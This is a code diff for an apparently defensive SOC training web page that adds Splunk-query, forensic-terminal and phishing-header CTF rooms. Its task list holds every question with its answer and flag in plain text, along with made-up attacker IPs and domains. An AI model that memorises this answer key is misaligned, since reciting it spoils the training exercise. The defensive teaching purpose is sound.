+    // 3. TASKS & FLAG DEFINITIONS (10 TASKS = 1000 XP)
+    // =========================================================================
+    const TASKS = [
+      // Room 1
+      { id: "r1_t1", room: "room1", xp: 100, answers: ["185.220.101.44"], placeholder: "x.x.x.x",
+        qAr: "1) شغّل استعلام كشف التخمين (index=auth action=failure | stats count by src_ip) — ما هو عنوان الـ IP المهاجم؟",
+        qEn: "1) Run the Brute-Force stats query (index=auth action=failure | stats count by src_ip) — What is the attacker's source IP?",
+        hAr: "اضغط زر Brute-Force Stats أعلى جدول السجلات وستجد الـ IP صاحب أكبر عدد محاولات فاشلة.",
+        hEn: "Click the 'Brute-Force Stats' chip above the table and check the IP with the highest failure count." },
+      { id: "r1_t2", room: "room1", xp: 100, answers: ["ahmed.soc"], placeholder: "username",
+        qAr: "2) ابحث في (index=auth action=success) — ما اسم الحساب الذي تمكن المهاجم من اختراقه بعد التخمين؟",
+        qEn: "2) Query (index=auth action=success) — Which user account was compromised after the brute-force burst?",
+        hAr: "ابحث عن سجل النجاح ذي الخطورة العالية (high) القادم من نفس الـ IP المهاجم.",
+        hEn: "Look for the high-severity success event originating from the attacker's IP." },
+      { id: "r1_t3", room: "room1", xp: 100, answers: ["sync-update-cdn.xyz"], placeholder: "domain.tld",
+        qAr: "3) افحص (index=dns) أو (index=windows event_id=4688) — ما هو نطاق التحكم والقيادة (C2 Domain) المشبوه؟",
+        qEn: "3) Inspect (index=dns) or (index=windows event_id=4688) — What is the malicious C2 domain?",
+        hAr: "النطاق ينتهي بامتداد .xyz ويظهر في أمر PowerShell وسجلات DNS.",
+        hEn: "The domain ends in .xyz and appears in both the PowerShell command and DNS logs." },
+      { id: "r1_t4", room: "room1", xp: 100, answers: ["SIYAJ{splunk_t1_hunter}"], placeholder: "SIYAJ{...}",
+        qAr: "4) افحص (index=proxy) لاستخراج العلم (Flag) المرسل أثناء تسريب البيانات (Exfiltration):",
+        qEn: "4) Query (index=proxy) to extract the Flag sent during the HTTP POST exfiltration:",
+        hAr: "انظر إلى معامل ?tag= داخل رابط HTTP_POST المشبوه.",
+        hEn: "Check the ?tag= parameter inside the suspicious HTTP_POST URL." },
+
+      // Room 2
+      { id: "r2_t1", room: "room2", xp: 100, answers: ["mz", "4d 5a", "4d5a", "pe32"], placeholder: "MZ or 4D 5A",
+        qAr: "1) نفّذ الأمر `file invoice_2026.pdf.exe` — ما هي ترويسة البايتات الحقيقية (Magic-Bytes) التي كشفت أنه ملف تنفيذي وليس PDF؟",
+        qEn: "1) Run `file invoice_2026.pdf.exe` — What Magic-Bytes header exposed it as a Windows executable instead of a PDF?",
+        hAr: "الإجابة حرفان (MZ) أو بصيغة Hex هي (4D 5A).",
+        hEn: "The two-letter ASCII signature is MZ (or hex 4D 5A)." },
+      { id: "r2_t2", room: "room2", xp: 100, answers: ["SIYAJ{magic_bytes_caught}"], placeholder: "SIYAJ{...}",
+        qAr: "2) نفّذ الأمر `strings invoice_2026.pdf.exe` واستخرج العلم المخفي داخل الملف:",
+        qEn: "2) Run `strings invoice_2026.pdf.exe` and submit the hidden artifact flag:",
+        hAr: "ابحث في السطر الأخير من مخرجات strings عن SIYAJ{...}.",
+        hEn: "Check the last line of the strings output for SIYAJ{...}." },
+      { id: "r2_t3", room: "room2", xp: 100, answers: ["SIYAJ{base64_decoded_ctf}"], placeholder: "SIYAJ{...}",
+        qAr: "3) فك تشفير الملف باستخدام `base64 -d encoded_c2.b64` وأدخل العلم الناتج:",
+        qEn: "3) Decode the payload with `base64 -d encoded_c2.b64` and enter the resulting flag:",
+        hAr: "يمكنك الضغط على الزر السريع `base64 -d encoded_c2.b64` فوق الطرفية مباشرة.",
+        hEn: "Click the quick command chip `base64 -d encoded_c2.b64` above the terminal." },
+
+      // Room 3
+      { id: "r3_t1", room: "room3", xp: 100, answers: ["nbe-verify-eg.top"], placeholder: "evil-domain.tld",
+        qAr: "1) من ترويسة `Return-Path` ورابط التصيّد — ما هو النطاق المزوّر الحقيقي الذي أرسل منه المهاجم؟",
+        qEn: "1) From the `Return-Path` header and phishing URL — What is the attacker's actual sending domain?",
+        hAr: "انظر للسطر Return-Path باللون الأحمر في الدليل.",
+        hEn: "Check the red Return-Path line in the raw email headers." },
+      { id: "r3_t2", room: "room3", xp: 100, answers: ["verify-desk@proton-drop.xyz"], placeholder: "email@domain",
+        qAr: "2) إذا ضغط الضحية على «رد»، إلى أي بريد إلكتروني (`Reply-To`) ستصل بياناته المسروقة؟",
+        qEn: "2) If the victim hits Reply, which `Reply-To` address receives their stolen data?",
+        hAr: "انظر للسطر المميّز باللون الذهبي Reply-To.",
+        hEn: "Look at the gold-highlighted Reply-To header." },
+      { id: "r3_t3", room: "room3", xp: 100, answers: ["p=reject", "reject"], placeholder: "p=...",
+        qAr: "3) ما هي أقوى سياسة DMARC يجب تفعيلها في DNS لرفض رسائل الانتحال تلقائياً بدل `p=none`؟",
+        qEn: "3) Which strict DMARC policy should replace `p=none` in DNS to automatically reject spoofed emails?",
+        hAr: "السياسة التي ترفض الرسالة تماماً هي p=reject.",
+        hEn: "The strict enforcement directive is p=reject." }
+    ];
+
+    const I18N = {
+      ar: {
+        brand: "أكاديمية سياج التفاعلية", navHome: "الرئيسية", navArena: "مختبرات العمليات (Labs)", navPortal: "بوابة الويب", navContact: "تواصل معنا", navDownload: "تحميل سياج", privacy: "سياسة الخصوصية",
+        kicker: "HANDS-ON SOC • SPLUNK SIEM • DFIR TERMINAL • CTF",
+        title: "ساحة التدريب السيبراني العملي (Siyaj Labs)",
+        sub: "طبّق بنفسك كما في TryHackMe: اكتب استعلامات Splunk SPL حقيقية، شغّل أوامر الـ Terminal على ملفات حادث فعلي، واستخرج الأعلام (Flags).",
+        resetBtn: "إعادة ضبط التقدم",
+        r1Title: "تحقيق هجوم حي عبر Splunk SPL", r1Sub: "ابحث داخل سجلات Auth وWindows وDNS واكشف المهاجم وC2",
+        r2Title: "طرفية التحقيق الرقمي وفحص الملفات", r2Sub: "شغّل file وsha256sum وstrings وbase64 -d لاستخراج الأعلام",
+        r3Title: "تحليل ترويسات التصيد وSPF/DMARC", r3Sub: "افحص ترويسة بريد احتيالي بنكي وحدد نقاط الفشل والانتحال",
+        splHead: "محرك بحث السجلات (Siyaj SPL Simulator)", runQuery: "تشغيل الاستعلام",
+        r1TasksHead: "مهام التحقيق (أدخل الإجابات للتحقق)", termHead: "طرفية سياج للتحقيق الرقمي (analyst@siyaj:~/evidence)",
+        r2TasksHead: "مهام فحص الأدلة واستخراج الأعلام", emlHead: "دليل بريد تصيّد خام (phishing_alert.eml)", r3TasksHead: "مهام تحليل التصيد وحماية النطاق",
+        submit: "تحقق", hint: "عرض تلميح", solvedTxt: "✓ تم الحل بنجاح!", wrongTxt: "✗ إجابة غير مطابقة — راجع الدليل أو التلميح."
+      },
       en: {
-        brand: "Siyaj Academy", navHome: "Home", navTracks: "Tracks", navLabs: "Splunk & SOC Labs", navCtf: "CTF Arena", navPortal: "Web Portal", navDownload: "Download Siyaj",
-        badge: "SOC • SIEM / Splunk • Threat Hunting • CTF",
-        heroH1: "Siyaj Academy for Practical SOC Operations & Cyber Defense",
-        heroP: "An applied training hub combining strong defensive fundamentals with hands-on labs in SOC alert triage, Splunk SPL & SIEM detection engineering, malware/URL analysis, and CTF challenges.",
-        ctaTracks: "Explore the 4 Tracks", ctaLabs: "Try Splunk SPL Labs", ctaPortal: "Open Web Security Portal",
-        tracksKicker: "CORE TRAINING TRACKS", tracksTitle: "Professional Tracks at Siyaj Academy", tracksSub: "Built to sharpen your real-world readiness as a Tier 1 SOC Analyst and defensive security engineer.",
-        labsKicker: "HANDS-ON SIEM & DETECTION LABS", labsTitle: "SIEM, Splunk SPL & Detection Labs", labsSub: "Practical query templates for detecting brute-force attacks, risky DNS queries, and validating file integrity.",
-        ctfKicker: "CAPTURE THE FLAG & PRACTICAL ARENA", ctfTitle: "CTF Challenges & Digital Forensics (DFIR)",
-        ctfDesc: "Practice PCAP packet analysis, IOC extraction, Magic-Bytes & SHA-256 verification, and phishing chain triage — reach out to contribute or suggest new lab scenarios.",
-        ctfBtn: "Contact Academy Team", backHome: "Back to Siyaj Platform", privacy: "Privacy Policy",
-        tracks: [
-          { tag: "TRACK 01 • SOC TIER 1", title: "Security Operations Center (SOC)", desc: "Alert triage, distinguishing True vs. False Positives, and writing crisp escalation reports.", items: ["Incident Response lifecycle (PICERL)", "Phishing email & SPF/DKIM/DMARC header analysis", "Documenting IOCs and executive incident summaries"] },
-          { tag: "TRACK 02 • SIEM & SPLUNK", title: "SIEM & Splunk Log Analytics", desc: "Build live dashboards and write high-signal SPL queries to detect unauthorized access.", items: ["Core SPL commands (stats, bin, eval, rex)", "Detecting Brute-Force & Password Spraying", "Correlating Firewall, DNS, and Windows Event logs"] },
-          { tag: "TRACK 03 • THREAT HUNTING", title: "Threat Hunting, File & URL Triage", desc: "Inspect executables, archives, and suspicious links safely using hashes and cloud sandboxes.", items: ["Binary header inspection (Magic-Bytes) & SHA-256", "Tracing redirect chains with urlscan.io & VirusTotal", "Mapping adversary behaviors to MITRE ATT&CK"] },
-          { tag: "TRACK 04 • CTF & FORENSICS", title: "CTF Challenges & Digital Forensics", desc: "Hands-on exercises extracting forensic artifacts across networks, endpoints, and web apps.", items: ["Network packet analysis (Wireshark / PCAP)", "Web security fundamentals (OWASP Top 10)", "Identity hardening with MFA & Passkeys"] }
-        ],
-        labs: [
-          { tag: "SPLUNK SPL • AUTH", title: "Detecting Brute-Force Attempts", desc: "Production SPL query identifying source IPs with 10+ failed logins inside a 5-minute window:", code: "index=security sourcetype=auth_logs action=failure\n| bin _time span=5m\n| stats count as failed_attempts by _time, src_ip, user\n| where failed_attempts >= 10\n| sort - failed_attempts" },
-          { tag: "SPLUNK SPL • DNS", title: "Hunting High-Risk Phishing TLDs", desc: "Query DNS logs to spot repeated lookups to high-risk TLDs commonly abused in phishing campaigns:", code: "index=network sourcetype=dns_logs\n| eval tld=mvindex(split(query,\".\"),-1)\n| where match(tld, \"^(xyz|top|click|zip|tk)$\")\n| stats count dc(src_ip) as hosts by query, tld\n| sort - count" },
-          { tag: "FILE TRIAGE • CLI", title: "Verifying SHA-256 Integrity", desc: "Quick commands to verify any downloaded binary against its official cryptographic digest:", code: "# PowerShell (Windows)\nGet-FileHash .\\siyaj-release.apk -Algorithm SHA256\n\n# Linux / macOS\nsha256sum siyaj-release.apk" }
-        ]
+        brand: "Siyaj Interactive Academy", navHome: "Home", navArena: "Interactive Labs", navPortal: "Web Portal", navContact: "Contact", navDownload: "Download Siyaj", privacy: "Privacy Policy",
+        kicker: "HANDS-ON SOC • SPLUNK SIEM • DFIR TERMINAL • CTF",
+        title: "Siyaj Hands-On Cyber Operations Arena",
+        sub: "Learn by doing like TryHackMe: run real Splunk SPL queries, investigate live artifacts in an interactive DFIR Terminal, and capture real CTF flags.",
+        resetBtn: "Reset Progress",
+        r1Title: "Live Splunk SIEM Investigation", r1Sub: "Hunt across Auth, Windows 4688, DNS & Proxy logs for the attacker",
+        r2Title: "DFIR Terminal & File Forensics", r2Sub: "Run file, sha256sum, strings & base64 -d to capture flags",
+        r3Title: "Phishing Headers & DMARC Defense", r3Sub: "Inspect raw .eml headers to uncover spoofing and DNS gaps",
+        splHead: "SIEM Query Engine (Siyaj SPL Simulator)", runQuery: "Run SPL",
+        r1TasksHead: "Investigation Tasks (Verify Flags)", termHead: "Siyaj DFIR Terminal (analyst@siyaj:~/evidence)",
+        r2TasksHead: "Artifact Analysis & CTF Flags", emlHead: "Raw Phishing Evidence (phishing_alert.eml)", r3TasksHead: "Phishing & Email Auth Tasks",
+        submit: "Verify", hint: "Show Hint", solvedTxt: "✓ Flag Verified!", wrongTxt: "✗ Incorrect — check the evidence or hint."
       }
     };
 
     let lang = localStorage.getItem("siyaj_lang") || "ar";
-    function render() {
-      const d = DICT[lang] || DICT.ar;
+    let solved = {};
+    try { solved = JSON.parse(localStorage.getItem("siyaj_academy_solved") || "{}"); } catch (_) { solved = {}; }
+
+    function saveSolved() {
+      localStorage.setItem("siyaj_academy_solved", JSON.stringify(solved));
+      updateProgressUI();
+    }
+
+    function updateProgressUI() {
+      const ids = Object.keys(solved).filter((k) => solved[k]);
+      const xp = ids.reduce((acc, id) => {
+        const t = TASKS.find((x) => x.id === id);
+        return acc + (t ? t.xp : 0);
+      }, 0);
+      document.getElementById("xpVal").textContent = xp;
+      document.getElementById("solvedVal").textContent = ids.length;
+      document.getElementById("xpFill").style.width = Math.min(100, (xp / 1000) * 100) + "%";
+
+      let rank = "SOC Trainee";
+      if (xp >= 1000) rank = "Siyaj Lead Responder";
+      else if (xp >= 700) rank = "Threat Hunter";
+      else if (xp >= 300) rank = "SOC Analyst Tier 1";
+      document.getElementById("rankBadge").innerHTML = "&#128737; " + rank;
+
+      ["room1", "room2", "room3"].forEach((rm, idx) => {
+        const total = TASKS.filter((t) => t.room === rm).length;
+        const done = TASKS.filter((t) => t.room === rm && solved[t.id]).length;
+        document.getElementById("r" + (idx + 1) + "Stat").textContent = done + "/" + total;
+      });
+    }
+
+    // =========================================================================
+    // 4. SPLUNK SPL ENGINE
+    // =========================================================================
+    function runSplQuery(raw) {
+      const q = (raw || "index=*").trim();
+      const parts = q.split("|").map((s) => s.trim()).filter(Boolean);
+      const searchPart = parts[0] || "index=*";
+      const tokens = searchPart.match(/(?:[^\s"]+|"[^"]*")+/g) || [];
+
+      let rows = LOGS.slice();
+      for (const tok of tokens) {
+        const clean = tok.replace(/^"|"$/g, "");
+        if (clean.includes("=")) {
+          const idx = clean.indexOf("=");
+          const k = clean.slice(0, idx).toLowerCase();
+          const v = clean.slice(idx + 1).toLowerCase();
+          if (v === "*") continue;
+          rows = rows.filter((r) => {
+            const val = String(r[k] ?? "").toLowerCase();
+            if (v.includes("*")) {
+              const rx = new RegExp("^" + v.replace(/[.+?^${}()|[\]\\]/g, "\\$&").replace(/\*/g, ".*") + "$", "i");
+              return rx.test(val) || rx.test(r.msg.toLowerCase());
+            }
+            return val === v || (k === "query" && r.msg.toLowerCase().includes(v));
+          });
+        } else {
+          const needle = clean.toLowerCase();
+          rows = rows.filter((r) => JSON.stringify(r).toLowerCase().includes(needle));
+        }
+      }
+
+      // Support "| stats count by <field>"
+      const statsPipe = parts.find((p) => /^stats\s+count\s+by\s+/i.test(p));
+      const wrap = document.getElementById("splResults");
+      if (statsPipe) {
+        const field = statsPipe.replace(/^stats\s+count\s+by\s+/i, "").trim().split(/[\s,]+/)[0];
+        const map = {};
+        rows.forEach((r) => {
+          const key = r[field] || "unknown";
+          map[key] = (map[key] || 0) + 1;
+        });
+        const agg = Object.entries(map).sort((a, b) => b[1] - a[1]);
+        document.getElementById("splCount").textContent = agg.length + " Grouped Results (from " + rows.length + " events)";
+        wrap.innerHTML = '<table class="log-table"><thead><tr><th>' + field + '</th><th>count</th></tr></thead><tbody>' +
+          agg.map(([k, c]) => '<tr><td><strong>' + k + '</strong></td><td class="' + (c >= 5 ? "sev-high" : "sev-low") + '">' + c + '</td></tr>').join("") +
+          '</tbody></table>';
+        return;
+      }
+
+      document.getElementById("splCount").textContent = rows.length + " Events Matched";
+      if (!rows.length) {
+        wrap.innerHTML = '<div style="padding:18px;color:var(--muted);font-family:JetBrains Mono,monospace">0 events matched query: ' + q.replace(/</g, "&lt;") + '</div>';
+        return;
+      }
+      wrap.innerHTML = '<table class="log-table"><thead><tr><th>Time</th><th>Index</th><th>ID</th><th>User</th><th>Src IP</th><th>Message</th></tr></thead><tbody>' +
+        rows.map((r) => '<tr><td style="white-space:nowrap">' + r.ts.slice(11) + '</td><td>' + r.index + '</td><td>' + r.event_id + '</td><td>' + r.user + '</td><td class="sev-' + r.severity + '">' + r.src_ip + '</td><td>' + r.msg.replace(/</g, "&lt;") + '</td></tr>').join("") +
+        '</tbody></table>';
+    }
+
+    // =========================================================================
+    // 5. INTERACTIVE DFIR TERMINAL ENGINE
+    // =========================================================================
+    const termScreen = document.getElementById("termScreen");
+    function termPrint(text, cls) {
+      const div = document.createElement("div");
+      if (cls) div.className = cls;
+      div.textContent = text;
+      termScreen.appendChild(div);
+      termScreen.scrollTop = termScreen.scrollHeight;
+    }
+
+    function initTerminal() {
+      termScreen.innerHTML = "";
+      termPrint("Siyaj DFIR Forensic Sandbox v2.0 (Read-Only Evidence Mount)", "term-line-cmd");
+      termPrint("Type `help` or `ls` to begin inspecting /home/analyst/evidence\n");
+    }
+
+    function execTerm(raw) {
+      const cmd = (raw || "").trim();
+      if (!cmd) return;
+      termPrint("analyst@siyaj:~/evidence$ " + cmd, "term-line-cmd");
+      const parts = cmd.split(/\s+/);
+      const bin = parts[0].toLowerCase();
+      const arg1 = parts[1] || "";
+      const arg2 = parts[2] || "";
+
+      if (bin === "clear") { initTerminal(); return; }
+      if (bin === "help") {
+        termPrint("Available DFIR Commands:\n  ls                  - List evidence files\n  cat <file>          - Read text file\n  file <file>         - Inspect true Magic-Bytes header\n  sha256sum <file>    - Compute SHA-256 hash\n  strings <file>      - Extract readable ASCII strings\n  grep <word> <file>  - Search inside file\n  base64 -d <file>    - Decode Base64 payload\n  clear               - Clear terminal");
+        return;
+      }
+      if (bin === "pwd") { termPrint("/home/analyst/evidence"); return; }
+      if (bin === "ls") { termPrint(Object.keys(VFS).join("    ")); return; }
+      if (bin === "cat") {
+        if (!VFS[arg1]) return termPrint("cat: " + arg1 + ": No such file", "term-line-err");
+        termPrint(VFS[arg1].content);
+        return;
+      }
+      if (bin === "file") {
+        if (!VFS[arg1]) return termPrint("file: " + arg1 + ": Cannot open", "term-line-err");
+        termPrint(arg1 + ": " + VFS[arg1].type, "term-line-flag");
+        return;
+      }
+      if (bin === "sha256sum") {
+        if (!VFS[arg1]) return termPrint("sha256sum: " + arg1 + ": No such file", "term-line-err");
+        termPrint(VFS[arg1].sha256 + "  " + arg1);
+        return;
+      }
+      if (bin === "strings") {
+        if (!VFS[arg1]) return termPrint("strings: " + arg1 + ": No such file", "term-line-err");
+        VFS[arg1].strings.forEach((s) => termPrint(s, s.includes("SIYAJ{") ? "term-line-flag" : ""));
+        return;
+      }
+      if (bin === "base64" && arg1 === "-d") {
+        if (!VFS[arg2]) return termPrint("base64: " + arg2 + ": No such file", "term-line-err");
+        try { termPrint(atob(VFS[arg2].content.trim()), "term-line-flag"); }
+        catch (_) { termPrint("base64: invalid base64 input", "term-line-err"); }
+        return;
+      }
+      if (bin === "grep") {
+        if (!VFS[arg2]) return termPrint("grep: usage: grep <pattern> <file>", "term-line-err");
+        const hits = (VFS[arg2].strings || []).concat(VFS[arg2].content.split("\n")).filter((l) => l.toLowerCase().includes(arg1.toLowerCase()));
+        termPrint(hits.length ? [...new Set(hits)].join("\n") : "(no match)");
+        return;
+      }
+      termPrint("bash: " + bin + ": command not found (type `help`)", "term-line-err");
+    }
+
+    // =========================================================================
+    // 6. RENDER TASKS & I18N
+    // =========================================================================
+    function renderTasks() {
+      const d = I18N[lang] || I18N.ar;
+      ["room1", "room2", "room3"].forEach((rm) => {
+        const container = document.getElementById(rm + "Tasks");
+        const list = TASKS.filter((t) => t.room === rm);
+        container.innerHTML = list.map((t) => {
+          const isDone = Boolean(solved[t.id]);
+          return (
+            '<div class="task-card ' + (isDone ? "solved" : "") + '" data-tid="' + t.id + '">' +
+              '<div class="task-head"><strong style="font-size:.82rem;color:var(--muted)">TASK #' + t.id.toUpperCase() + '</strong><span class="task-xp">' + (isDone ? "✓ +" : "+") + t.xp + ' XP</span></div>' +
+              '<div class="task-q">' + (lang === "ar" ? t.qAr : t.qEn) + '</div>' +
+              '<div class="flag-row">' +
+                '<input class="flag-input" type="text" value="' + (isDone ? t.answers[0] : "") + '" placeholder="' + t.placeholder + '" ' + (isDone ? "disabled" : "") + ' />' +
+                '<button class="btn ' + (isDone ? "btn-ghost" : "btn-primary") + ' verify-btn" type="button" ' + (isDone ? "disabled" : "") + '>' + (isDone ? "✓" : d.submit) + '</button>' +
+              '</div>' +
+              '<div class="task-msg ' + (isDone ? "ok" : "") + '">' + (isDone ? d.solvedTxt : "") + '</div>' +
+              '<button class="hint-btn" type="button">&#128161; ' + d.hint + '</button>' +
+              '<div class="hint-box">' + (lang === "ar" ? t.hAr : t.hEn) + '</div>' +
+            '</div>'
+          );
+        }).join("");
+
+        container.querySelectorAll(".task-card").forEach((card) => {
+          const tid = card.getAttribute("data-tid");
+          const task = TASKS.find((x) => x.id === tid);
+          const input = card.querySelector(".flag-input");
+          const btn = card.querySelector(".verify-btn");
+          const msg = card.querySelector(".task-msg");
+          const hBtn = card.querySelector(".hint-btn");
+          const hBox = card.querySelector(".hint-box");
+
+          hBtn.addEventListener("click", () => {
+            hBox.style.display = hBox.style.display === "block" ? "none" : "block";
+          });
+
+          const check = () => {
+            const val = input.value.trim().toLowerCase();
+            if (task.answers.some((a) => a.toLowerCase() === val)) {
+              solved[tid] = true;
+              saveSolved();
+              renderTasks();
+            } else {
+              msg.className = "task-msg err";
+              msg.textContent = (I18N[lang] || I18N.ar).wrongTxt;
+            }
+          };
+          btn.addEventListener("click", check);
+          input.addEventListener("keydown", (e) => { if (e.key === "Enter") check(); });
+        });
+      });
+    }
+
+    function applyLang() {
+      const d = I18N[lang] || I18N.ar;
       document.documentElement.lang = lang;
       document.documentElement.dir = lang === "ar" ? "rtl" : "ltr";
       document.getElementById("acLangBtn").textContent = lang === "ar" ? "EN" : "AR";
-      document.querySelectorAll("[data-ac]").forEach(function (el) {
+      document.querySelectorAll("[data-ac]").forEach((el) => {
         const k = el.getAttribute("data-ac");
         if (d[k]) el.textContent = d[k];
       });
-      document.getElementById("tracksGrid").innerHTML = d.tracks.map(function (t) {
-        return '<article class="card"><span class="track-badge">' + t.tag + '</span><h3>' + t.title + '</h3><p>' + t.desc + '</p><ul>' + t.items.map(function (i) { return '<li>' + i + '</li>'; }).join("") + '</ul></article>';
-      }).join("");
-      document.getElementById("labsGrid").innerHTML = d.labs.map(function (l) {
-        return '<article class="card"><span class="track-badge">' + l.tag + '</span><h3>' + l.title + '</h3><p>' + l.desc + '</p><pre class="code-snippet">' + l.code.replace(/</g, "&lt;") + '</pre></article>';
-      }).join("");
+      renderTasks();
+      updateProgressUI();
     }
-    document.getElementById("acLangBtn").addEventListener("click", function () {
+
+    // Events
+    document.querySelectorAll(".room-tab").forEach((tab) => {
+      tab.addEventListener("click", () => {
+        document.querySelectorAll(".room-tab").forEach((x) => x.classList.remove("active"));
+        document.querySelectorAll(".room-panel").forEach((x) => x.classList.remove("active"));
+        tab.classList.add("active");
+        document.getElementById(tab.getAttribute("data-room")).classList.add("active");
+      });
+    });
+
+    document.getElementById("splRunBtn").addEventListener("click", () => runSplQuery(document.getElementById("splInput").value));
+    document.getElementById("splInput").addEventListener("keydown", (e) => { if (e.key === "Enter") runSplQuery(e.target.value); });
+    document.querySelectorAll(".spl-preset").forEach((b) => {
+      b.addEventListener("click", () => {
+        const q = b.getAttribute("data-q");
+        document.getElementById("splInput").value = q;
+        runSplQuery(q);
+      });
+    });
+
+    const termInput = document.getElementById("termInput");
+    document.getElementById("termRunBtn").addEventListener("click", () => { execTerm(termInput.value); termInput.value = ""; });
+    termInput.addEventListener("keydown", (e) => { if (e.key === "Enter") { execTerm(termInput.value); termInput.value = ""; } });
+    document.getElementById("termClearBtn").addEventListener("click", initTerminal);
+    document.querySelectorAll(".term-preset").forEach((b) => {
+      b.addEventListener("click", () => execTerm(b.getAttribute("data-c")));
+    });
+
+    document.getElementById("acLangBtn").addEventListener("click", () => {
       lang = lang === "ar" ? "en" : "ar";
       localStorage.setItem("siyaj_lang", lang);
-      render();
+      applyLang();
     });
-    render();
+
+    document.getElementById("resetLabBtn").addEventListener("click", () => {
+      solved = {};
+      saveSolved();
+      renderTasks();
+    });
+
+    initTerminal();
+    runSplQuery("index=*");
+    applyLang();
   })();
   </script>
 </body>
